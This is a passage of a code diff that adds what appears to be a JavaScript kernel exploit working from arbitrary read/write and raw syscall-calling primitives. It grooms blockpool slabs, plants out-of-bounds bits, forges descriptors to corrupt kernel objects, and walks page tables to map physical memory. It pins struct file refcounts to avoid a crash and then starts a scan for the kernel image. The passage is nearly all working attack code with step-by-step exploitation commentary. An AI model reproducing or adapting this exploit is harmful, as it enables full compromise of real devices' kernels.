+      var e = QWf(mm.va, mm.off);
+      o.path.push("L" + L + "[" + idx + "]=" + e.s);
+      if ((e.lo & 1) === 0) { o.err = "level " + L + " entry not present"; return o; }
+      var frame = ((e.hi & 0xfffff) * 4294967296) + ((e.lo & 0xfffff000) >>> 0);
+      if (L > 0 && L < 3 && (e.lo & 0x80) !== 0) {
+        var msk = (L === 1) ? 0x3fffffff : 0x1fffff;
+        o.phys = (frame - (frame % (msk + 1))) + (lo & msk);
+        o.large = (L === 1) ? "1GiB" : "2MiB"; o.ok = true; return o;
+      }
+      tbl = frame;
+    }
+    o.phys = tbl + (lo & 0xfff);
+    o.ok = true;
+    return o;
+  }
+
+  function srRun(fdList, tag) {
+    try {
+      var RAx = out.RAref;
+      if (!fdList || !fdList.length) {
+        if (sr.VERDICT === "NOT-RUN") { sr.VERDICT = "NOTHING-OPEN"; sr.SAFE = true;
+          CK("SR-VERDICT", tag + ": no pool open -- 82627DA0 never runs"); }
+        return;
+      }
+      if (!RAx || !RAx.MAPP || !RAx.OURS || !RAx.QWR) {
+        sr.VERDICT = "NO-WINDOW"; sr.SAFE = false;
+        sr.HALT = "the physical window or our struct proc was never "
+                + "established, so " + fdList.length + " open pool(s) cannot "
+                + "be neutralised. DO NOT start anything that kills this "
+                + "process.";
+        CK("SR-STOP", tag + ": " + sr.HALT); return;
+      }
+      if (sr.SAFE === true && sr.method) {
+        CK("SR-SKIP", tag + ": already safe by " + sr.method
+           + " -- the destructor cannot reach the release walk, so there "
+           + "is nothing left to neutralise object by object");
+        return;
+      }
+      sr.ran = true;
+      var MAPPf = RAx.MAPP, QWf = RAx.QWR, DHx = RAx.DHI;
+
+      var FOPS = -1;
+      if (out.KXSELF && out.KXSELF.txt)
+        FOPS = (((out.KXSELF.txt >>> 0) + 0x1A77D10) >>> 0);
+      else if (RAx.slide && RAx.slide.slide)
+        FOPS = (((0x83C77D10 + (parseInt(RAx.slide.slide, 16) >>> 0)) >>> 0));
+      sr.fops_expect = (FOPS < 0) ? null : hx(0xffffffff, FOPS);
+
+      var srBad = 0, srRun_n = 0;
+      for (var sv = 0; sv < sr.recs.length; sv++) sr.recs[sv]._live = false;
+
+      for (var si = 0; si < fdList.length; si++) {
+        var sfd = fdList[si];
+        if (sr.done["f" + sfd]) continue;
+        srRun_n++;
+        var rec = { fd: sfd, pass: tag, OK: false };
+        sr.recs.push(rec);
+        var srOfsRec = RAx.FDOF(parseInt(RAx.OURS.phys, 16) >>> 0, "sr" + tag);
+        if (!srOfsRec.ok) { rec.err = "filedesc: " + srOfsRec.err; srBad++;
+          CK("SR-REJECT", "fd" + sfd + " " + rec.err); continue; }
+        var srOfs = srOfsRec.slots[0];
+        rec.fd_ofiles = srOfs.s;
+        if (srOfs.hi !== DHx) { rec.err = "fd_ofiles is not DMAP: " + srOfs.s;
+          srBad++; CK("SR-REJECT", "fd" + sfd + " " + rec.err); continue; }
+        var mSlot = MAPPf(((srOfs.lo >>> 0) + sfd * 8) >>> 0, "sro" + sfd);
+        if (!mSlot.ok) { rec.err = "fd slot page: " + mSlot.err; srBad++;
+          CK("SR-REJECT", "fd" + sfd + " " + rec.err); continue; }
+        p.read4(mSlot.va.add32(0x800));
+        var sFP = QWf(mSlot.va, mSlot.off);
+        rec.file = sFP.s;
+        if (sFP.hi !== DHx) { rec.err = "struct file * is not DMAP: " + sFP.s;
+          srBad++; CK("SR-REJECT", "fd" + sfd + " " + rec.err); continue; }
+        var mFile = MAPPf(sFP.lo >>> 0, "srf" + sfd);
+        if (!mFile.ok) { rec.err = "struct file page: " + mFile.err; srBad++;
+          CK("SR-REJECT", "fd" + sfd + " " + rec.err); continue; }
+        if (mFile.off + 0x2c > 0x10000) {
+          rec.err = "struct file straddles the 64 KiB window"; srBad++;
+          CK("SR-REJECT", "fd" + sfd + " " + rec.err); continue; }
+        p.read4(mFile.va.add32(0x800));
+        rec.file_phys = h32((sFP.lo >>> 0));
+        rec._base = mFile.va.add32(mFile.off);
+        rec._live = true;
+      }
+
+      srEvict();
+      for (var sj = 0; sj < sr.recs.length; sj++) {
+        var rec2 = sr.recs[sj];
+        if (!rec2._live || sr.done["f" + rec2.fd]) continue;
+        var sfd2 = rec2.fd, fB = rec2._base;
+        var fData = { hi: p.read4(fB.add32(0x04)) >>> 0,
+                      lo: p.read4(fB.add32(0x00)) >>> 0 };
+        var fOps  = { hi: p.read4(fB.add32(0x0C)) >>> 0,
+                      lo: p.read4(fB.add32(0x08)) >>> 0 };
+        var fType = p.read4(fB.add32(0x20)) & 0xffff;
+        var fCnt  = p.read4(fB.add32(0x28)) >>> 0;
+        rec2.f_data  = hx(fData.hi, fData.lo);
+        rec2.f_ops   = hx(fOps.hi, fOps.lo);
+        rec2.f_type  = fType;
+        rec2.f_count = h32(fCnt);
+
+        var why = [];
+        if (fType !== 17)
+          why.push("f_type " + fType + " != 17");
+        if (FOPS >= 0) {
+          if (!((fOps.hi >>> 0) === 0xffffffff && (fOps.lo >>> 0) === FOPS))
+            why.push("f_ops " + rec2.f_ops + " != the blockpool fileops "
+                     + sr.fops_expect);
+        } else if ((fOps.hi >>> 0) !== 0xffffffff)
+          why.push("f_ops is not a kernel-image pointer: " + rec2.f_ops);
+        if (!((fData.hi >>> 0) === 0xffffff80 || fData.hi === DHx))
+          why.push("f_data is neither KVA nor DMAP: " + rec2.f_data);
+        if (!(fCnt >= 1 && fCnt <= 64))
+          why.push("f_count " + rec2.f_count + " is not a live refcount");
+        if (why.length) {
+          rec2.err = why.join("; "); srBad++;
+          CK("SR-REJECT", "fd" + sfd2 + " the object at " + rec2.file_phys
+             + " is not this pool's struct file -- " + rec2.err);
+          continue;
+        }
+
+        p.write4(fB.add32(0x28), 0x40000000);
+        srEvict();
+        rec2.after = h32(p.read4(fB.add32(0x28)) >>> 0);
+
+        rec2.dup = null; rec2.DUPPROOF = null;
+        if (WANT[41] && WANT[6]) {
+          var dfd2 = callAddr(WANT[41].addr, sfd2).i32 | 0;
+          if (dfd2 >= 0) {
+            srEvict();
+            var cUp = p.read4(fB.add32(0x28)) >>> 0;
+            callAddr(WANT[6].addr, dfd2);
+            srEvict();
+            var cDn = p.read4(fB.add32(0x28)) >>> 0;
+            rec2.dup = "dup -> " + h32(cUp) + ", close -> " + h32(cDn);
+            rec2.DUPPROOF = (cUp === 0x40000001 && cDn === 0x40000000);
+          } else rec2.dup = "dup failed errno=" + E();
+        }
+
+        rec2.alive = "" + cnt(sfd2);
+        rec2.OK = (rec2.after === "0x40000000")
+               && (rec2.alive.split(",").length === 4)
+               && (rec2.DUPPROOF !== false);
+        if (!rec2.OK) srBad++; else sr.done["f" + sfd2] = true;
+        CK("SR-PIN", "fd" + sfd2 + " struct file " + rec2.file + " at "
+           + rec2.file_phys + " -- f_type 17, f_ops " + rec2.f_ops
+           + " == blockpool fileops, f_data " + rec2.f_data
+           + ".  f_count " + rec2.f_count + " -> " + rec2.after
+           + (rec2.dup ? ("; " + rec2.dup
+                          + " DUPPROOF=" + rec2.DUPPROOF) : "")
+           + "; the fd still answers 0x4010A802 (" + rec2.alive
+           + ") so fdrop never reaches fo_close and 82627DA0 never runs."
+           + "  OK=" + rec2.OK);
+      }
+
+      var stillBad = 0, seen = {};
+      for (var rz = 0; rz < sr.recs.length; rz++) {
+        var fz = sr.recs[rz].fd;
+        if (seen["f" + fz]) continue;
+        if (sr.done["f" + fz]) { seen["f" + fz] = 1; continue; }
+        seen["f" + fz] = 1; stillBad++;
+      }
+      sr.bad = stillBad;
+      sr.SAFE = (stillBad === 0);
+      sr.VERDICT = sr.SAFE ? "SAFE-TO-DIE" : "NOT-SAFE";
+      CK("SR-VERDICT", tag + ": " + srRun_n + " pool(s) examined, "
+         + (srRun_n - srBad) + " neutralised this pass, " + stillBad
+         + " still unsafe overall -- " + sr.VERDICT);
+    } catch (srEx) {
+      sr.EXC = "" + srEx; sr.SAFE = false; sr.VERDICT = "EXCEPTION";
+      CK("SR-EXC", tag + ": " + srEx);
+    }
+    try { window.__SR_SAFE = !!sr.SAFE; window.__SR = sr; } catch (srE2) { }
+  }
+
+  try {
+    var rows = [], WIN = null;
+
+    var gpool = [];
+    for (var g = 0; g < 44; g++) {
+      var gf = callAddr(WANT[653].addr, 0).i32|0;
+      if (gf < 0) break;
+      gpool.push(gf);
+    }
+    out.A_neighbourhood = { opened: gpool.length, closed: 0,
+      why: "kept OPEN. Closing them puts their 0x14000 slabs on the per-CPU "
+         + "qcache LIFO, so the next opens pop in REVERSE order (A+0x14000 is "
+         + "then not V) and once the bucket drains A lands on fresh KVA with "
+         + "nothing mapped above it -- that is the Fatal trap 12 at "
+         + "A+0x14278 the Fire P checkpoints pinned." };
+    CK("NEIGHBOURHOOD", gpool.length + " pools opened and kept open; "
+       + "first fd " + (gpool.length ? gpool[0] : -1)
+       + " last fd " + (gpool.length ? gpool[gpool.length-1] : -1));
+    if (gpool.length < 8) {
+      out.HALTED = "only " + gpool.length + " neighbourhood pools opened -- "
+                 + "refusing to issue an OOB write without a mapped neighbour";
+      CK("HALT", out.HALTED);
+    }
+
+    for (var ii = 0; ii < NP && WIN === null && !out.HALTED; ii++) {
+      var P = PR[ii], row = { pair: P.pair, close_order: P.close_order,
+                              M1: P.M1, Hgate: P.Hgate, expect_array: P.expect_array };
+      CK("PAIR", "pair " + P.pair + " " + P.close_order + " begins");
+      if (!P.Hgate_free) { row.SKIP = "gate H not free -- no write issued";
+        CK("PAIR-SKIP", "pair " + P.pair + " gate H not free"); rows.push(row); continue; }
+
+      row.groom = "shared run of " + gpool.length + " pools, NONE closed "
+                + "-- A/V/W come from fresh ascending slab space";
+
+      var Afd = callAddr(WANT[653].addr, 0).i32|0;
+      var Vfd = callAddr(WANT[653].addr, 0).i32|0;
+      var Wfd = callAddr(WANT[653].addr, 0).i32|0;
+      row.fds = { A: Afd, V: Vfd, W: Wfd };
+
+      if (Wfd >= 0) pools.push(Wfd);
+      if (Vfd >= 0) pools.push(Vfd);
+      if (Afd >= 0) pools.push(Afd);
+      if (Afd < 0 || Vfd < 0 || Wfd < 0) { row.SKIP = "a pool did not open";
+        CK("PAIR-SKIP", "pair " + P.pair + " pool open failed"); rows.push(row); continue; }
+      row.W_empty = cnt(Wfd);
+      CK("POOLS", "pair " + P.pair + " A=" + Afd + " V=" + Vfd + " W=" + Wfd
+         + " W counters " + row.W_empty);
+
+      row.prime = { blk: P.Vprime, bit: P.Vprimebit };
+      row.prime.imp = imp(Vfd, P._Vprime, 1); row.prime.c1 = cnt(Vfd);
+      if (row.prime.imp.rc !== 0) { row.SKIP = "V prime import";
+        CK("PAIR-SKIP", "pair " + P.pair + " prime import errno "
+           + row.prime.imp.errno); rows.push(row); continue; }
+      var pmv = mp(Vfd, 0x200000);
+      row.prime.mmap = pmv.ok ? pmv.raw : ("FAIL " + pmv.errno); row.prime.c2 = cnt(Vfd);
+      if (!pmv.ok) { row.SKIP = "V prime mmap";
+        CK("PAIR-SKIP", "pair " + P.pair + " prime mmap failed"); rows.push(row); continue; }
+      row.prime.munmap = callAddr(WANT[73].addr, pmv.va, 0x200000).i32|0;
+      row.prime.c3 = cnt(Vfd);
+      if (!/^0x0,0x1,0x0,0x0$/.test(row.prime.c3)) { row.SKIP = "V not primed, c3=" + row.prime.c3;
+        CK("PAIR-SKIP", "pair " + P.pair + " not primed " + row.prime.c3);
+        rows.push(row); continue; }
+      CK("PRIMED", "pair " + P.pair + " V primed " + row.prime.c3);
+
+      row.A = {};
+      row.A.imp = imp(Afd, P._kb, 3); row.A.c1 = cnt(Afd);
+      if (row.A.imp.rc !== 0) { row.SKIP = "A import";
+        CK("PAIR-SKIP", "pair " + P.pair + " A import errno " + row.A.imp.errno);
+        rows.push(row); continue; }
+      var am = mpS(Afd, "pair " + P.pair + " A");
+      row.A.maplen = am.ok ? h32(am.len) : null;
+      row.A.ladder = am.ladder;
+      row.A.mmap = am.ok ? am.raw : ("FAIL " + am.errno); row.A.c2 = cnt(Afd);
+      if (!am.ok) { row.SKIP = "A mmap";
+        CK("PAIR-SKIP", "pair " + P.pair + " A mmap failed"); rows.push(row); continue; }
+      CK("A-654", "pair " + P.pair + " about to 654 A at " + am.raw + " len 0x20000");
+      row.A.map654 = callAddr(WANT[654].addr, am.va, 0x20000, 3, PROT, 0).i32|0;
+      if (row.A.map654 !== 0) row.A.errno654 = E();
+      row.A.c3 = cnt(Afd);
+      if (row.A.map654 !== 0) { row.SKIP = "A 654";
+        CK("PAIR-SKIP", "pair " + P.pair + " A 654 rc " + row.A.map654);
+        rows.push(row); continue; }
+
+      p.write4(am.va.add32(0x400), (0xA0DE0000 | P.pair) >>> 0);
+      row.A.marker = h32(p.read4(am.va.add32(0x400)));
+      row.A.base_before_V = dws(am.va, 16);
+      if (row.A.marker !== h32((0xA0DE0000 | P.pair) >>> 0)) {
+        row.SKIP = "A marker did not read back";
+        CK("PAIR-SKIP", "pair " + P.pair + " marker " + row.A.marker);
+        rows.push(row); continue; }
+      CK("A-READY", "pair " + P.pair + " marker " + row.A.marker + " at Ava+0x400");
+
+      CK("GATE-IMPORT", "pair " + P.pair + " OOB import H=" + P.Hgate
+         + " -> A+0x" + (0x8278 + idxA*8).toString(16)
+         + " = V+0x" + (0x8278 + idxA*8 - 0x14000).toString(16)
+         + " bit " + P.M1bit);
+      row.gate_oob = imp(Afd, P._Jgate, 1);
+      row.A_cnt_after_gate = cnt(Afd);
+      if (row.gate_oob.rc !== 0) { row.SKIP = "gate import failed";
+        CK("PAIR-SKIP", "pair " + P.pair + " gate import errno " + row.gate_oob.errno);
+        rows.push(row); continue; }
+      CK("GATE-DONE", "pair " + P.pair + " plant issued, A " + row.A_cnt_after_gate);
+
+      row.V = {};
+      row.V.imp = imp(Vfd, P._b0, NORD); row.V.c1 = cnt(Vfd);
+      if (row.V.imp.rc !== 0) { row.SKIP = "V import";
+        CK("PAIR-SKIP", "pair " + P.pair + " V import errno " + row.V.imp.errno);
+        rows.push(row); continue; }
+      var vm = mpL(Vfd, NORD * 0x10000, "pair " + P.pair + " V");
+      row.V.maplen = vm.ok ? h32(vm.len) : null;
+      row.V.ladder = vm.ladder;
+      row.V.mmap = vm.ok ? vm.raw : ("FAIL " + vm.errno); row.V.c2 = cnt(Vfd);
+      if (!vm.ok) { row.SKIP = "V mmap";
+        CK("PAIR-SKIP", "pair " + P.pair + " V mmap failed"); rows.push(row); continue; }
+      CK("V-654", "pair " + P.pair + " about to 654 V at " + vm.raw
+         + " len 0x" + (NORD * 0x10000).toString(16)
+         + " -- this consumes the planted bit if V is at A+0x14000");
+      row.V.map654 = callAddr(WANT[654].addr, vm.va, NORD * 0x10000,
+                              3, PROT, 0).i32|0;
+      if (row.V.map654 !== 0) row.V.errno654 = E();
+      row.V.c3 = cnt(Vfd);
+      CK("V-654-DONE", "pair " + P.pair + " rc " + row.V.map654 + " V " + row.V.c3);
+
+      var snaps = [], hits = {}, nhit = 0;
+      for (var sn = 0; sn < 8; sn++) {
+        var sx = dws(am.va, 16);
+        var sig = sx.slice(0, 8).join(",");
+        var seen = false;
+        for (var sy = 0; sy < snaps.length; sy++)
+          if (snaps[sy].sig === sig) { snaps[sy].n++; seen = true; }
+        if (!seen) snaps.push({ n: 1, sig: sig, read: sn, dwords: sx });
+        for (var lk = 0; lk < 8; lk++)
+          if (sx[lk] === P.expect_array[lk] && !hits[lk]) { hits[lk] = true; nhit++; }
+        p.read4(am.va.add32(0x800));
+      }
+      row.snapshots = snaps;
+      var hl = [];
+      for (var hk = 0; hk < 8; hk++) if (hits[hk]) hl.push(hk);
+      row.lanes_matched = hl; row.lane_count = nhit;
+      row.GATE = (row.V.map654 === 0) && (nhit > 0);
+      CK("GATE-VERDICT", "pair " + P.pair + " lanes " + (hl.length ? hl.join("/") : "none")
+         + " GATE=" + row.GATE);
+      rows.push(row);
+      if (row.GATE) WIN = { i: ii, Afd: Afd, Vfd: Vfd, Wfd: Wfd,
+                            Ava: am.va, Vva: vm.va };
+    }
+    out.F_pairs = rows;
+    out.F_GATE = WIN === null ? null : { pair: PR[WIN.i].pair,
+      close_order: PR[WIN.i].close_order, fds: { A: WIN.Afd, V: WIN.Vfd, W: WIN.Wfd },
+      Ava: hx(WIN.Ava.hi, WIN.Ava.lo), Vva: hx(WIN.Vva.hi, WIN.Vva.lo) };
+    out.F_reading = WIN === null
+      ? "no pair reached GATE: neither polarity put V at A+0x14000. Nothing "
+      + "beyond the one-bit plants was written, and no 826289E0 was driven."
+      : "GATE PASSED on pair " + PR[WIN.i].pair + " (" + PR[WIN.i].close_order
+      + " close). [V+0x138] is the page A maps at Ava+0, so 826289E0 now takes "
+      + "descriptors written from userland.";
+
+    var IDX_B = 0x17B7;
+    var WRAP = [];
+    for (var wb0 = 0x10; wb0 <= 0x3F; wb0++)
+      WRAP.push((ST_LIVE | (IDX_B << 6) | wb0) >>> 0);
+    var NWRAP = WRAP.length;
+    var BB = 0x2800;
+
+    var JW_REAL = PR.length ? PR[0]._Jw : -1;
+    var NPROBE = NSWEEP;
+    var PROBES = [], leafSeen = {}, lvl1Seen = {}, lvl2Seen = {};
+    for (var pn = 0; pn < NPROBE; pn++) {
+      var dsc = _descOf(pn);
+      var kk2 = dsc >>> 6, bb2 = dsc & 63;
+      PROBES.push({ n: pn, k: kk2, bit: bb2, desc: dsc,
+                    phys: "0x" + _physOf(pn).toString(16),
+                    mib: Math.floor(_physOf(pn) / 1048576) });
+      leafSeen[kk2 + ":" + bb2] = [kk2, bb2];
+      lvl1Seen[(0x1000 + (kk2 >>> 6)) + ":" + (kk2 & 63)] = [0x1000 + (kk2 >>> 6), kk2 & 63];
+      lvl2Seen[(kk2 >>> 6)] = kk2 >>> 6;
+    }
+
+    var fl2 = [], fl1 = [], flf = [];
+    for (var z2 in lvl2Seen)
+      fl2.push((ST_LIVE | ((BB + 0x1040) << 6) | lvl2Seen[z2]) >>> 0);
+    for (var z1 in lvl1Seen)
+      fl1.push((ST_LIVE | ((BB + lvl1Seen[z1][0]) << 6) | lvl1Seen[z1][1]) >>> 0);
+    for (var zf in leafSeen)
+      flf.push((ST_LIVE | ((BB + leafSeen[zf][0]) << 6) | leafSeen[zf][1]) >>> 0);
+    for (var a2 = 0; a2 < fl2.length; a2++) WRAP.push(fl2[a2]);
+    for (var a1 = 0; a1 < fl1.length; a1++) WRAP.push(fl1[a1]);
+    for (var af = 0; af < flf.length; af++) WRAP.push(flf[af]);
+
+    WRAP.push(DESC_FB);
+    var NFORGE = WRAP.length - NWRAP;
+    out.A_forge_shape = { n_probe: NPROBE, lvl2: fl2.length, lvl1: fl1.length,
+      leaf: flf.length, total_forge: NFORGE, total_desc: WRAP.length,
+      mode: "RECON", spacing: h32(SPACING), contiguous: false,
+      kmax_used: PROBES.length ? PROBES[PROBES.length - 1].k : -1,
+      w_real_leaf_qword: JW_REAL < 0 ? null : h32(JW_REAL >>> 6),
+      matches_plan: (PROBES.length === NSWEEP)
+                    && ((48 + _ncnt(leafSeen) + _ncnt(lvl1Seen)
+                         + _ncnt(lvl2Seen) + 1) === NDESC_PLAN),
+      span: PROBES.length
+        ? (PROBES[0].phys + " .. " + PROBES[PROBES.length - 1].phys
+           + " (" + PROBES[0].mib + ".." + PROBES[PROBES.length - 1].mib
+           + " MiB) CONTIGUOUS")
+        : "none" };
+    out.A_wrap_plan = {
+      n_wrap: NWRAP, n_forge: NFORGE, n_total: WRAP.length, n_probe: NPROBE,
+      probe_first: PROBES.length ? PROBES[0] : null,
+      probe_last: PROBES.length ? PROBES[PROBES.length - 1] : null,
+      wrap_range: h32(WRAP[0]) + ".." + h32(WRAP[NWRAP - 1]),
+      forge: [h32(WRAP[NWRAP]), h32(WRAP[NWRAP+1]), h32(WRAP[NWRAP+2])],
+      forge_lands: ["W+0x" + (0x8278 + (BB + 0x1040) * 8 - 0x14000).toString(16),
+                    "W+0x" + (0x8278 + (BB + 0x1000) * 8 - 0x14000).toString(16),
+                    "W+0x" + (0x8278 + (BB + 0x0000) * 8 - 0x14000).toString(16)],
+      forge_in_object: (0x8278 + (BB + 0x1040) * 8 - 0x14000) < 0x10480,
+      why: "the full 48-bit wrap forces [W+0x30] to 0xFFFFFFFFFFFF0000 whatever "
+         + "it held, so physical = (desc<<16) - 0x10000 with no unknown. bit 1 "
+         + "so desc = 1 + n*" + DESCSTEP + " puts slot n at physical n*"
+         + h32(SPACING) + ". W holds ONE real block and the mmap borrowed it, "
+         + "so bitmap B has no real set bit and forged k 0x0.."
+         + h32(KMAX_FORGE) + " is handed out ascending whatever its position "
+         + "-- the reach bound is W's 0x10480 object, i.e. k <= 0xfff." };
+
+    if (WIN !== null) {
+      keep.push(WIN.Afd); keep.push(WIN.Vfd); keep.push(WIN.Wfd);
+      var TP = { desc: h32(DESC_W),
+        aim: "V+0x" + (0x8278 + IDX_W*8).toString(16) + " = W+0x50, bit 63 "
+           + "= bit 31 of activeB; the destructor never reads activeB",
+        W_before: cnt(WIN.Wfd), V_before: cnt(WIN.Vfd), A_before: cnt(WIN.Afd) };
+
+      var WPRE = { ok: false, want: 1,
+        why: "one real block: the mmap borrows it, bitmap B ends up empty of "
+           + "real bits, so forged bit position stops mattering" };
+      WPRE.imp = imp(WIN.Wfd, PR[WIN.i]._Jw, 1);
+      WPRE.c1 = cnt(WIN.Wfd);
+      if (WPRE.imp.rc !== 0) {
+        WPRE.err = "W import errno " + WPRE.imp.errno;
+        CK("WPRE-FAIL", WPRE.err);
+      } else {
+
+        WPRE.ladder = [];
+        for (var wl = 0; wl < WMAP_TRY.length; wl++) {
+          var wtry = mp(WIN.Wfd, WMAP_TRY[wl]);
+          WPRE.ladder.push(h32(WMAP_TRY[wl]) + (wtry.ok ? ":ok"
+                           : (":errno" + wtry.errno)));
+          if (wtry.ok) { WPRE.wmp = wtry; WMAPLEN = WMAP_TRY[wl]; break; }
+        }
+        if (!WPRE.wmp) WPRE.wmp = { ok: false, errno: E() };
+        WPRE.maplen = h32(WMAPLEN);
+        WPRE.reaim_blocks = ((WMAPLEN / 0x10000) | 0) - NSWEEP;
+        WPRE.mmap = WPRE.wmp.ok ? WPRE.wmp.raw : ("FAIL " + WPRE.wmp.errno);
+        CK("WPRE-LADDER", "blockpool mmap ladder " + WPRE.ladder.join(" ")
+           + " => len " + WPRE.maplen + ", re-aim budget "
+           + WPRE.reaim_blocks + " blocks ("
+           + ((WPRE.reaim_blocks / 16) | 0) + " 16-page windows)");
+        WPRE.c2 = cnt(WIN.Wfd);
+        WPRE.ok = WPRE.wmp.ok;
+        CK("WPRE", "W imported " + WPRE.want + " real block at "
+           + h32(PR[WIN.i]._Jw) + ", mmap " + WPRE.mmap
+           + " (len " + WPRE.maplen + "), counters "
+           + WPRE.c1 + " -> " + WPRE.c2);
+      }
+      out.B_wpre = WPRE;
+
+      TP.legit_first8 = dws(WIN.Ava, 8);
+      for (var wi = 0; wi < WRAP.length; wi++)
+        p.write4(WIN.Ava.add32(wi * 4), WRAP[wi]);
+      p.read4(WIN.Ava.add32(0x800));
+      TP.wrap_readback = dws(WIN.Ava, WRAP.length);
+      TP.wrap_expect_first = h32(WRAP[0]);
+      TP.wrap_expect_last = h32(WRAP[WRAP.length - 1]);
+      TP.wrap_n = WRAP.length;
+      var okw = 0;
+      for (var wj = 0; wj < WRAP.length; wj++)
+        if (TP.wrap_readback[wj] === h32(WRAP[wj])) okw++;
+      TP.wrap_lanes_ok = okw;
+      TP.wrote = TP.wrap_readback[0];
+      TP.wrote2 = TP.wrap_readback[0];
+      TP.desc = h32(WRAP[0]);
+      TP.desc_array = TP.wrap_readback.slice(0, 8);
+
+      var stbad = [];
+      for (var wk = 0; wk < WRAP.length; wk++)
+        if ((WRAP[wk] & 0x30000000) !== 0x10000000) stbad.push(h32(WRAP[wk]));
+      TP.state_violations = stbad.length ? stbad : "none";
+      if (stbad.length) {
+        TP.ABORT = "a forged descriptor has a panicking state field";
+        CK("WRAP-ABORT", "state violations " + stbad.join(","));
+      }
+      if (!TP.ABORT && TP.wrap_lanes_ok < WRAP.length) {
+        TP.ABORT = "only " + TP.wrap_lanes_ok + " of " + WRAP.length
+                 + " forged descriptors read back -- no 655 issued";
+        CK("WRAP-ABORT", TP.ABORT);
+      }
+      if (TP.ABORT) {
+        CK("WRAP-HALT", "nothing was released, V still holds its blocks");
+      } else {
+        CK("WRAP-655", "driving 826289E0 with " + WRAP.length
+           + " descriptors " + TP.wrap_expect_first + ".." + TP.wrap_expect_last
+           + " via 655 on " + hx(WIN.Vva.hi, WIN.Vva.lo)
+           + " len 0x" + (WRAP.length * 0x10000).toString(16)
+           + " -- sets bits 0x10..0x3F of [W+0x30]");
+        TP.arr_before = dws(WIN.Ava, 8);
+        TP.rc655 = callAddr(WANT[655].addr, WIN.Vva,
+                            WRAP.length * 0x10000, 0).i32|0;
+        TP.errno655 = TP.rc655 === 0 ? 0 : E();
+        TP.arr_after = dws(WIN.Ava, 8);
+
+        TP.EMITTED = (TP.arr_before[0] === h32(DESC_W)) && (TP.arr_after[0] === "0x0");
+        if (TP.rc655 !== 0) TP.errno655 = E();
+        TP.W_after = cnt(WIN.Wfd);
+        TP.V_after = cnt(WIN.Vfd);
+        p.read4(WIN.Ava.add32(0x800));
+        TP.W_reread = cnt(WIN.Wfd);
+        CK("TRIPLE-DONE", "rc655 " + TP.rc655 + " W before " + TP.W_before
+           + " after " + TP.W_after);
+        var wb = ("" + TP.W_before).split(","), wa = ("" + TP.W_after).split(",");
+        var wr = ("" + TP.W_reread).split(",");
+        TP.activeB_before = wb.length === 4 ? wb[2] : null;
+        TP.activeB_after  = wa.length === 4 ? wa[2] : null;
+        TP.activeB_reread = wr.length === 4 ? wr[2] : null;
+        TP.TRIPLE = (TP.rc655 === 0) &&
+          ((parseInt(TP.activeB_after, 16) & 0x80000000) !== 0 ||
+           (parseInt(TP.activeB_reread, 16) & 0x80000000) !== 0);
+        TP.reading = TP.TRIPLE
+          ? "W IS AT V+0x14000. Bit 31 of W's activeB was set from userland "
+          + "through 826289E0, so the same index family reaches W+0x30 "
+          + "(idx 0x17B7) and the 14.02 release wrap is now reachable."
+          : "W is NOT at V+0x14000 (or 826289E0 did not run): quote "
+          + "activeB_before/after and rc655, and do not conclude from TRIPLE "
+          + "alone. The bit may have landed in slab slack, which is harmless.";
+      }
+      out.G_triple = TP;
+
+      if (!TP.ABORT && TP.rc655 === 0 && typeof WPRE !== "undefined" && WPRE.ok) {
+        var PH = { Jw: h32(PR[WIN.i]._Jw),
+          predicted_desc: 1,
+          predicted_phys: "0x0",
+          phys_if_forge_missed: "0x"
+            + ((PR[WIN.i]._Jw + 1) * 0x10000 - 0x10000).toString(16),
+          why: "PTE = (desc<<16) + ([W+0x30] | 0x...067 | attr); desc is the RAW "
+             + "block index on the map path (8225cbc0 movsxd rax, dword [r12]) "
+             + "and [W+0x30] is now 0xFFFFFFFFFFFF0000, so physical = "
+             + "(J<<16) - 0x10000." };
+        PH.imp = WPRE.imp; PH.c1 = WPRE.c1;
+        PH.mmap = WPRE.mmap; PH.c2 = WPRE.c2;
+        {
+          var wmp = WPRE.wmp;
+          {
+            PH.sweep = []; PH.hits = []; PH.elf = []; PH.krn = [];
+
+        PH.w_after_wrap = cnt(WIN.Wfd);
+        PH.freeB_expect = h32(PROBES.length);
+        PH.freeB_got = PH.w_after_wrap.split(",")[0];
+        PH.FREEB_FORGED = (PH.freeB_got === h32(PROBES.length));
+        CK("FREEB-GATE", "W counters " + PH.w_after_wrap + " -- freeB want "
+           + PH.freeB_expect + " got " + PH.freeB_got + " FORGED="
+           + PH.FREEB_FORGED);
+        if (!PH.FREEB_FORGED) {
+          PH.HALTED = "freeB was not forged (" + PH.freeB_got + " != "
+                    + PH.freeB_expect + "); no 654 issued";
+          CK("FREEB-HALT", PH.HALTED);
+        } else
+        CK("SWEEP-654", "ONE 654 for all " + PROBES.length + " blocks at "
+               + wmp.raw + " len 0x" + (PROBES.length * 0x10000).toString(16)
+               + " -- physical " + PROBES[0].phys + ".."
+               + PROBES[PROBES.length - 1].phys + " at " + (SPACING / 1048576) + " MiB spacing");
+            PH.sweep_len = PROBES.length * 0x10000;
+            PH.WMAP_COVERS = (PH.sweep_len <= WMAPLEN);
+            CK("WMAP-GATE", "sweep len 0x" + PH.sweep_len.toString(16)
+               + " vs W mmap len 0x" + WMAPLEN.toString(16)
+               + " COVERS=" + PH.WMAP_COVERS);
+            if (!PH.WMAP_COVERS) {
+              PH.HALTED = "W's vm_map_entry is shorter than the sweep len; "
+                        + "82629CF0 would return EINVAL. No 654 issued.";
+              CK("WMAP-HALT", PH.HALTED);
+            }
+            if (PH.FREEB_FORGED && PH.WMAP_COVERS)
+              PH.map654 = callAddr(WANT[654].addr, wmp.va,
+                                   PH.sweep_len, 3, PROT, 0).i32|0;
+            if (PH.map654 !== 0 && PH.WMAP_COVERS) PH.errno654 = E();
+            PH.c3 = cnt(WIN.Wfd);
+            CK("SWEEP-654-DONE", "rc " + PH.map654
+               + (PH.map654 !== 0 ? " errno " + PH.errno654 : "")
+               + " W " + PH.c3);
+            if (PH.map654 === 0) {
+
+              var KTAB = [
+      { va: "0xffffffff82200000", delta: 0x0, seg: "0xffffffff82200000", p: [0x464c457f,0x9010102,0x0,0x0] },
+      { va: "0xffffffff82400000", delta: 0x200000, seg: "0xffffffff82200000", p: [0x60,0x4cd38948,0x8b48e789,0x45894800] },
+      { va: "0xffffffff82600000", delta: 0x400000, seg: "0xffffffff82200000", p: [0xe5894855,0x8626e95d,0x9090ffe8,0x90909090] },
+      { va: "0xffffffff82800000", delta: 0x600000, seg: "0xffffffff82200000", p: [0x100,0xd8b4800,0x20470ec,0x74c98548] },
